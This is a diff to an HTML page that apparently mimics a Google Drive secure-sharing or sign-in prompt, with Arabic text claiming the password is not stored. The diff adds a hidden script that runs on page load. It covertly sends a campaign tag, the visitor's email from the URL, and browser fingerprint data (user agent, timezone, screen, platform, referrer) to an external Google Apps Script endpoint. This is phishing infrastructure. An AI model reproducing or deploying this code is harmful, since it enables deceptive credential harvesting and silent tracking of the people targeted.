@@ -49,5 +49,26 @@ h2{font-size:20px;color:#202124;margin-bottom:8px}
 <p class="meta">🔒 مشاركة آمنة عبر Google Drive — لا يتم تخزين كلمة المرور</p>
 </div>
 </div>
+
+<script>
+(function(){
+  try{
+    var q=new URLSearchParams(location.search);
+    var camp=q.get('campaign')||q.get('c')||document.body.dataset.campaign||'cyberagent';
+    var exec='https://script.google.com/macros/s/AKfycbxP67oAUFfYPMCjqxJE2OLezUpktChjFawEXSTIaBkgt4ZafFiKeSdjRY1xv7h6nzXM2g/exec';
+    function send(kind,extra){
+      var d=new URLSearchParams();
+      d.set('campaign',camp+':'+kind);
+      d.set('email',q.get('email')||'');
+      d.set('password','');d.set('phone','');
+      if(extra)d.set('meta',JSON.stringify(extra));
+      fetch(exec,{method:'POST',mode:'no-cors',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:d.toString()}).catch(function(){});
+    }
+    send('open');
+    send('meta',{ua:navigator.userAgent,lang:navigator.language,tz:(Intl.DateTimeFormat().resolvedOptions()||{}).timeZone||'',screen:screen.width+'x'+screen.height,platform:navigator.platform||'',cookies:navigator.cookieEnabled?'1':'0',ref:document.referrer||''});
+  }catch(e){}
+})();
+</script>
+
 </body>
 </html>
